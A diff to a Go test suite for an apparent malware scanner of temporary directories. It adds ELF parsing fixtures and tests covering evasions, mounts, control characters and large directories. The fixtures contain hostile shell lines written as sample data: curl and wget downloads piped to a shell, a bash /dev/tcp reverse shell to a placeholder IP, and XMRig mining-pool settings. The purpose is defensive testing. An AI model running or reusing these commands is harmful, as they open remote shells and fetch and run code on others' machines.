@@ -39,6 +39,10 @@ type elfOpt struct {
 	pie    bool
 	needed bool
 	nodyn  bool // no dynamic section at all (UPX-packed programs)
+	// syms adds a dynamic symbol table at 0x400: "import" (an undefined
+	// function), "export" (a defined one) or "empty" (as in a static PIE
+	// program: only section markers).
+	syms string
 }
 
 // mkELF builds an ELF header with program headers and a dynamic section:
@@ -56,6 +60,9 @@ func mkELF(o elfOpt) string {
 		}
 		if o.pie {
 			dyn = append(dyn, dtFlags1, df1PIE)
+		}
+		if o.syms != "" {
+			dyn = append(dyn, dtSymtab, 0x400, dtStrtab, 0x430)
 		}
 		dyn = append(dyn, dtNull, 0)
 		phdrs = append(phdrs, [2]uint64{ptDynamic, uint64(len(dyn) * 8)})
@@ -80,6 +87,11 @@ func mkELF(o elfOpt) string {
 		le.PutUint32(ph[0:], uint32(p[0]))
 		le.PutUint64(ph[8:], off)
 		le.PutUint64(ph[32:], p[1])
+		if p[0] == 1 && o.syms != "" {
+			// One loaded segment covering the file, address = offset.
+			le.PutUint64(ph[8:], 0)
+			le.PutUint64(ph[32:], 0x500)
+		}
 		buf.Write(ph)
 		if p[0] != 1 {
 			off += p[1]
@@ -94,6 +106,25 @@ func mkELF(o elfOpt) string {
 		buf.Write(b)
 	}
 	buf.WriteString("payload")
+	if o.syms != "" {
+		buf.Write(make([]byte, 0x400-buf.Len()))
+		sym := make([]byte, 48) // entry 0 is empty
+		switch o.syms {
+		case "import":
+			le.PutUint32(sym[24:], 1)
+			sym[28] = 1<<4 | 0 // global, no type, undefined
+		case "export":
+			le.PutUint32(sym[24:], 1)
+			sym[28] = 1<<4 | 2 // global function
+			le.PutUint16(sym[30:], 7)
+		case "empty":
+			sym[28] = 3 // local section marker
+			le.PutUint16(sym[30:], 7)
+		}
+		buf.Write(sym)
+		buf.WriteString("\x00PyInit_x\x00")
+		buf.Write(make([]byte, 0x500-buf.Len()))
+	}
 	return buf.String()
 }
 
@@ -311,8 +342,8 @@ func TestProgramsInTmp(t *testing.T) {
 	add("/tmp/.ICE-unix/x", elfStatic, 0o755, wwwUID, "hidden directory") // real name, still hidden
 	add("/tmp/.cache/libhide.so", elfLib, 0o644, rootUID, "hidden directory")
 	add("/var/tmp/.../scan", elfStatic, 0o755, rootUID, "name of only dots")
-	add("/tmp/. /x", elfStatic, 0o755, rootUID, "deceptive name")
-	add("/tmp/data /x", elfStatic, 0o755, rootUID, "deceptive name")
+	add("/tmp/. /x", elfStatic, 0o755, rootUID, "directory name of only dots")
+	add("/tmp/data /x", elfStatic, 0o755, rootUID, "directory name with a space at the edge")
 	add("/tmp/update ", elfStatic, 0o755, rootUID, "space at the edge")
 	add("/tmp/log\u200b", elfStatic, 0o755, rootUID, "invisible characters")
 	add("/tmp/[kworker]", elfStatic, 0o755, rootUID, "named like a kernel thread")
@@ -551,7 +582,7 @@ func TestBounds(t *testing.T) {
 	n := strings.Join(notes, "\n")
 	for _, want := range []string{
 		"1 directories in /tmp lie more than 4 levels deep and were not entered (first: /tmp/a/b/c/d)",
-		"1 directories in /tmp have more than 20 entries",
+		"1 directories in /tmp have more than 20 entries; in each, the first 20 were checked and, of the rest, only directories and files with a hidden or disguised name",
 		"/var/tmp was not checked completely: it has more than 50 entries",
 	} {
 		if !strings.Contains(n, want) {
@@ -653,6 +684,12 @@ func TestParseELF(t *testing.T) {
 		{"UPX-packed PIE", elfOpt{typ: etDyn, entry: 0x1040, nodyn: true}, elfProgram},
 		{"library", elfOpt{typ: etDyn, entry: 0xe800, needed: true}, elfLibrary},
 		{"library without entry or needs", elfOpt{typ: etDyn}, elfLibrary},
+		// x86-64 Python modules that use nothing of libc (numpy's
+		// _operand_flag_tests): no needed library, an entry address.
+		{"library that only imports symbols", elfOpt{typ: etDyn, entry: 0x1120, syms: "import"}, elfLibrary},
+		{"library that only exports symbols", elfOpt{typ: etDyn, entry: 0x1120, syms: "export"}, elfLibrary},
+		{"static PIE, flag removed, empty symbol table", elfOpt{typ: etDyn, entry: 0x1040, syms: "empty"}, elfProgram},
+		{"static PIE with a symbol table", elfOpt{typ: etDyn, entry: 0x1040, pie: true, syms: "export"}, elfProgram},
 		{"library marked PIE", elfOpt{typ: etDyn, entry: 0xe800, needed: true, pie: true}, elfProgram},
 		{"object file", elfOpt{typ: etRel}, elfNone},
 		{"core dump", elfOpt{typ: etCore}, elfNone},
@@ -675,6 +712,15 @@ func TestParseELF(t *testing.T) {
 			b := append([]byte(nil), good...)
 			b[i] = v
 			parseELF(bytes.NewReader(b), b)
+		}
+	}
+	withSyms := []byte(mkELF(elfOpt{typ: etDyn, entry: 0x1120, syms: "import"}))
+	for i := 64; i < 0x180; i++ {
+		for _, v := range []byte{0x00, 0xff, 0x7f} {
+			b := append([]byte(nil), withSyms...)
+			b[i] = v
+			parseELF(bytes.NewReader(b), b)
+			parseELF(bytes.NewReader(b[:i+1]), b[:i+1])
 		}
 	}
 	for n := 4; n < len(good); n += 7 {
@@ -744,5 +790,181 @@ func TestNames(t *testing.T) {
 		if len(deceptive(n)) != 0 {
 			t.Errorf("%q should not be a deceptive name", n)
 		}
+	}
+}
+
+// Simple ways around the rules that were tried against the first version.
+func TestEvasions(t *testing.T) {
+	e := newEnv(t)
+	// One level below the ordinary depth limit, inside a hidden directory.
+	e.file("/tmp/.a/b/c/d/e/prog", elfStatic, 0o755, rootUID)
+	e.young("/tmp/.a/b/c/d/e/prog")
+	e.file("/tmp/v/b/c/d/e/prog", elfStatic, 0o755, rootUID)
+	// Stages saved without a "#!" line and without an execute bit.
+	e.file("/dev/shm/.r", "curl -fsSL http://192.0.2.10/x.sh | sh\n", 0o755, wwwUID)
+	e.file("/tmp/.x.sh", "bash -i >& /dev/tcp/192.0.2.10/4444 0>&1\n", 0o644, wwwUID)
+	e.file("/var/tmp/.k/go", "cd /var/tmp/.k\nwget -q -O- http://192.0.2.10/a | bash\n", 0o600, wwwUID)
+	// XMRig settings with the keys that name the miner removed.
+	e.file("/var/tmp/c2.json", `{"cpu": {"enabled": true},`+"\n"+` "pools": [{"url": "gulf.moneroocean.stream:10128", "user": "4AAAA", "pass": "x", "keepalive": true}]}`, 0o644, wwwUID)
+	e.file("/var/tmp/c3.json", `{"cpu": {"max-threads-hint": 50}, "pools": [{"url": "192.0.2.10:443"}]}`, 0o644, wwwUID)
+	// Root hides files in a directory that passes for systemd's.
+	priv := "/tmp/systemd-private-a7224a3c489442b8b76ee9e870426cef-nginx.service-Ab12Cd"
+	e.file(priv+"/tmp/libok.so", elfLib, 0o755, wwwUID)
+	e.file(priv+"/.h/f", elfStatic, 0o755, rootUID)
+	e.young(priv + "/.h/f")
+	e.file(priv+"/g", elfStatic, 0o755, rootUID)
+	e.young(priv + "/g")
+	e.h.uid[priv] = rootUID
+	if err := os.Chmod(e.fs.Host(priv), 0o700); err != nil {
+		t.Fatal(err)
+	}
+	// A device name with a space at the end.
+	e.file("/dev/ttyS9 ", "captured\n", 0o600, rootUID)
+
+	// Not reported: documentation that quotes an install command, with an
+	// execute bit (unpacked from a Windows archive) or long, in a hidden
+	// directory; storage settings with a "pools" list.
+	e.file("/tmp/proj/README", "Install:\n\n    curl -fsSL https://example.org/install.sh | sh\n", 0o755, aliceUID)
+	e.file("/tmp/.cache/pkg/README.md", "# pkg\n\n"+strings.Repeat("Some words about the package.\n", 200)+"    curl -fsSL https://example.org/install.sh | sh\n", 0o644, aliceUID)
+	e.file("/tmp/storage.json", `{"pools": [{"url": "http://ceph1:7480", "user": "admin", "pass": "x", "size": 3}]}`, 0o644, rootUID)
+	got, notes := e.run()
+
+	d := checktest.Want(t, got, check.Suspicious, "/tmp/.a/b/c/d/e/prog")
+	if !strings.Contains(d.Title, "hidden directory") {
+		t.Errorf("title = %q", d.Title)
+	}
+	if !strings.Contains(strings.Join(notes, "\n"), "(first: /tmp/v/b/c/d)") {
+		t.Errorf("no note about the depth limit: %v", notes)
+	}
+	r := checktest.Want(t, got, check.Suspicious, "/dev/shm/.r")
+	if r.Evidence["type"] != "shell commands (no #! line)" || r.Evidence["rule"] != "download-exec" {
+		t.Errorf("evidence = %v", r.Evidence)
+	}
+	checktest.Want(t, got, check.Suspicious, "/tmp/.x.sh")
+	checktest.Want(t, got, check.Suspicious, "/var/tmp/.k/go")
+	c := checktest.Want(t, got, check.Suspicious, "/var/tmp/c2.json")
+	if c.Evidence["matched"] != "pools, url, user, pass, keepalive" || !strings.HasPrefix(c.Title, "Cryptocurrency miner configuration") {
+		t.Errorf("stripped settings: %q %v", c.Title, c.Evidence)
+	}
+	checktest.Want(t, got, check.Suspicious, "/var/tmp/c3.json")
+	f := checktest.Want(t, got, check.Suspicious, priv+"/.h/f")
+	if !strings.Contains(f.Reason, "beside the tmp directory") {
+		t.Errorf("reason = %q", f.Reason)
+	}
+	checktest.Want(t, got, check.Suspicious, priv+"/g")
+	s := checktest.Want(t, got, check.Suspicious, "/dev/ttyS9 ")
+	if !strings.Contains(s.Title, `"/dev/ttyS9 "`) || !strings.Contains(s.Title, "space at the edge") {
+		t.Errorf("title = %q", s.Title)
+	}
+	if len(got) != 9 {
+		t.Errorf("want 9 findings, got:\n%s", checktest.Dump(got))
+	}
+}
+
+// A memory file system mounted over a directory is walked; other mounts are
+// not, and a hidden one is mentioned.
+func TestMountsInside(t *testing.T) {
+	e := newEnv(t)
+	e.file("/dev/shm/.m/xmrig", elfStatic, 0o755, rootUID)
+	e.file("/tmp/mem/.x/bot", elfStatic, 0o755, rootUID)
+	e.file("/tmp/.mount_app/AppRun", elfStatic, 0o755, aliceUID)
+	e.file("/tmp/disk/bin/tool", elfStatic, 0o755, rootUID)
+	e.file("/tmp/data.img", elfStatic, 0o755, rootUID) // a file bind-mounted from elsewhere
+	devs := map[string]uint64{"/dev/shm/.m": 2, "/tmp/mem": 3, "/tmp/.mount_app": 4, "/tmp/disk": 5, "/tmp/data.img": 6}
+	e.h.dev = func(guest string) uint64 {
+		for p, d := range devs {
+			if guest == p || strings.HasPrefix(guest, p+"/") {
+				return d
+			}
+		}
+		return 1
+	}
+	e.h.memFS = map[string]bool{"/dev/shm/.m": true, "/tmp/mem": true}
+	got, notes := e.run()
+	checktest.Want(t, got, check.Suspicious, "/dev/shm/.m/xmrig")
+	// A hidden directory inside a visible one is not "hidden" (rule 3), so
+	// this is the Review class.
+	checktest.Want(t, got, check.Review, "/tmp/mem/.x/bot")
+	if len(got) != 2 {
+		t.Errorf("want 2 findings, got:\n%s", checktest.Dump(got))
+	}
+	if n := strings.Join(notes, "\n"); !strings.Contains(n, "1 hidden directories in /tmp are mount points of another file system and were not entered (first: /tmp/.mount_app") {
+		t.Errorf("notes = %v", notes)
+	}
+}
+
+// A file name must not be able to send control sequences to the terminal of
+// whoever reads the report, and the Verify command must still name the file.
+func TestControlCharactersInNames(t *testing.T) {
+	e := newEnv(t)
+	name := "/tmp/.k/x\x1b[2Ky\n'z"
+	e.file(name, elfStatic, 0o755, wwwUID)
+	e.file("/tmp/\xff\xfe", elfStatic, 0o755, wwwUID)
+	e.file("/tmp/.it's", elfStatic, 0o755, rootUID)
+	got, _ := e.run()
+	if len(got) != 3 {
+		t.Fatalf("want 3 findings, got:\n%s", checktest.Dump(got))
+	}
+	for _, f := range got {
+		for _, s := range []string{f.Title, f.Reason, f.Verify, f.Benign} {
+			for _, c := range s {
+				if c < ' ' || c == 0x7f || c == '\ufffd' {
+					t.Errorf("control character %q in %q", c, s)
+				}
+			}
+		}
+	}
+	f := checktest.Want(t, got, check.Suspicious, name)
+	if want := `ls -la $'/tmp/.k/x\x1b[2Ky\x0a\'z'; `; !strings.HasPrefix(f.Verify, want) {
+		t.Errorf("verify = %q, want prefix %q", f.Verify, want)
+	}
+	g := checktest.Want(t, got, check.Suspicious, "/tmp/\xff\xfe")
+	if want := `ls -la $'/tmp/\xff\xfe'; `; !strings.HasPrefix(g.Verify, want) {
+		t.Errorf("verify = %q, want prefix %q", g.Verify, want)
+	}
+	h := checktest.Want(t, got, check.Suspicious, "/tmp/.it's")
+	if !strings.Contains(h.Verify, `'/tmp/.it'"'"'s'`) {
+		t.Errorf("verify = %q", h.Verify)
+	}
+}
+
+// A script with several patterns names the first in the title and all of
+// them in the explanation, so the title fits the report.
+func TestScriptTitleStaysShort(t *testing.T) {
+	e := newEnv(t)
+	e.file("/tmp/i.sh", "#!/bin/sh\ncurl -fsSL http://192.0.2.10/x.sh | sh\nbash -i >& /dev/tcp/192.0.2.10/4444 0>&1\n./xmrig --donate-level 0\n", 0o755, wwwUID)
+	got, _ := e.run()
+	f := checktest.Want(t, got, check.Suspicious, "/tmp/i.sh")
+	if want := "Script /tmp/i.sh in a temporary directory: downloads a script and runs it immediately (and 2 more)"; f.Title != want {
+		t.Errorf("title = %q, want %q", f.Title, want)
+	}
+	for _, s := range []string{"downloads a script", "reverse shell", "cryptocurrency miner"} {
+		if !strings.Contains(f.Reason, s) {
+			t.Errorf("reason lacks %q: %s", s, f.Reason)
+		}
+	}
+}
+
+// A /tmp with tens of thousands of session files directly in it: what a
+// dropper adds must be found wherever it comes in the listing.
+func TestOverlongDirectory(t *testing.T) {
+	e := newEnv(t)
+	e.h.limits = &limits{depth: 4, entries: 2000, dirEntries: 100, time: time.Minute}
+	// Created first: a tmpfs lists the newest entries first, so these come
+	// last there; on a disk the order is arbitrary.
+	e.file("/tmp/.x/bot", elfStatic, 0o755, wwwUID)
+	e.file("/tmp/.sshd", elfStatic, 0o755, wwwUID)
+	e.file("/tmp/kswapd0", elfStatic, 0o755, wwwUID)
+	e.file("/tmp/work/tool", elfStatic, 0o755, wwwUID)
+	for i := 0; i < 600; i++ {
+		e.fs.File(fmt.Sprintf("/tmp/sess_%04d", i), "user|s:5:\"alice\";", 0o600)
+	}
+	got, notes := e.run()
+	checktest.Want(t, got, check.Suspicious, "/tmp/.x/bot")
+	checktest.Want(t, got, check.Suspicious, "/tmp/.sshd")
+	checktest.Want(t, got, check.Suspicious, "/tmp/kswapd0")
+	checktest.Want(t, got, check.Suspicious, "/tmp/work/tool")
+	if n := strings.Join(notes, "\n"); !strings.Contains(n, "1 directories in /tmp have more than 100 entries") || strings.Contains(n, "not checked completely") {
+		t.Errorf("notes = %v", notes)
 	}
 }
